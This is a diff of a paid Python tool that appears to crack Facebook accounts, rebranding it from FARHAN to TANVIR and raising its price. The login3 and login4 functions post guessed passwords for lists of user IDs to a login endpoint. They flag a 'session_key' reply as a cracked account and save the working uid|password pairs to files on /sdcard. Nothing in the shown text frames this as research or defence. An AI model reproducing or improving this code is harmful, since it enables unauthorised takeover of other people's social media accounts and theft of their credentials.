@@ -636,7 +636,7 @@ os.system('espeak -a 300 " Your,   Real,  Name,"')
 os.system('espeak -a 300 "well,come to,FARHAN , tools"')
 os.system('xdg-open https://chat.whatsapp.com/BpFVshrM15W9rBErPkKH8I?mode=r_c')
 logo = f"""
-\033[33;1m╔━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━╗ _____                _ 
+\033[33;1m╔━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━╗                  
                       
 ████████╗░█████╗░███╗░░██╗██╗░░░██╗██╗██████╗░
 ╚══██╔══╝██╔══██╗████╗░██║██║░░░██║██║██╔══██╗
@@ -655,7 +655,7 @@ logo = f"""
 \33[38;5;160m[\033[1;97mᯤ\33[38;5;160m] \033[1;97mWHATAPP    \33[38;5;160m▶  \033[1;97m+8801323850908
 \33[38;5;160m[\033[1;97mᯤ\33[38;5;160m] \033[1;97mFEATURE    \33[38;5;160m▶  \033[1;97mOLD CLONE 
 \33[38;5;160m[\033[1;97mᯤ\33[38;5;160m] \033[1;97mVERSION    \33[38;5;160m▶  \033[1;97mPAID\33[38;5;37m≫ \033[1;97m1
-\33[38;5;160m[\033[1;97mᯤ\33[38;5;160m] \033[1;97mTOOL       \33[38;5;160m▶  \033[1;97mPADE\33[38;5;37m≫ \033[1;97m450tk
+\33[38;5;160m[\033[1;97mᯤ\33[38;5;160m] \033[1;97mTOOL       \33[38;5;160m▶  \033[1;97mPADE\33[38;5;37m≫ \033[1;97m500tk
 \33[38;5;37m━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━"""
 
 def clear():
@@ -943,12 +943,12 @@ def login3(uid):
             rp = requests.post(url,data=data,headers=head,allow_redirects=False,verify=True).json()
             if "session_key" in rp:            	
                 print(f'\r\r\r\r\r\33[38;5;37m[\x1b[38;5;46mASHIK\033[1;97m-\x1b[38;5;46mOK\33[38;5;37m] \x1b[38;5;46m{uid} \033[1;97m● \x1b[38;5;46m{pw}\033[1;97m');os.system('espeak -a 300 " Cracked Ok id,"')
-                open("/sdcard/FARHAN-M3-OLD-OK.txt","a").write(uid+"|"+pw+"\n")
+                open("/sdcard/TANVIR-M3-OLD-OK.txt","a").write(uid+"|"+pw+"\n")
                 cps.append(uid)
                 break
             elif "www.facebook.com" in rp['error']['message']:
                 print(f'\r\r\r\r\r\33[38;5;37m[\x1b[38;5;46mASHIK\033[1;97m-\x1b[38;5;46mOK\33[38;5;37m] \x1b[38;5;46m{uid} \033[1;97m● \x1b[38;5;46m{pw}\033[1;97m');os.system('espeak -a 300 " Cracked Ok id,"')
-                open("/sdcard/FARHAN-M3-OLD-OK.txt","a").write(uid+"|"+pw+"\n")
+                open("/sdcard/TANVIR-M3-OLD-OK.txt","a").write(uid+"|"+pw+"\n")
                 oks.append(uid)
                 break
             else:continue
@@ -1008,8 +1008,8 @@ def login4(uid):
                 cps.append(uid)
                 break
             elif "www.facebook.com" in rp['error']['message']:
-                print(f'\r\r\r\r\r\33[38;5;37m[\x1b[38;5;46mFARHAN\033[1;97m-\x1b[38;5;46mOK\33[38;5;37m] \x1b[38;5;46m{uid} \033[1;97m● \x1b[38;5;46m{pw}\033[1;97m');os.system('espeak -a 300 " Cracked Ok id,"')
-                open("/sdcard/FARHAN-M4-OLD-OK.txt","a").write(uid+"|"+pw+"\n")
+                print(f'\r\r\r\r\r\33[38;5;37m[\x1b[38;5;46mTANVIR\033[1;97m-\x1b[38;5;46mOK\33[38;5;37m] \x1b[38;5;46m{uid} \033[1;97m● \x1b[38;5;46m{pw}\033[1;97m');os.system('espeak -a 300 " Cracked Ok id,"')
+                open("/sdcard/TANVIR-M4-OLD-OK.txt","a").write(uid+"|"+pw+"\n")
                 oks.append(uid)
                 break
             else:continue
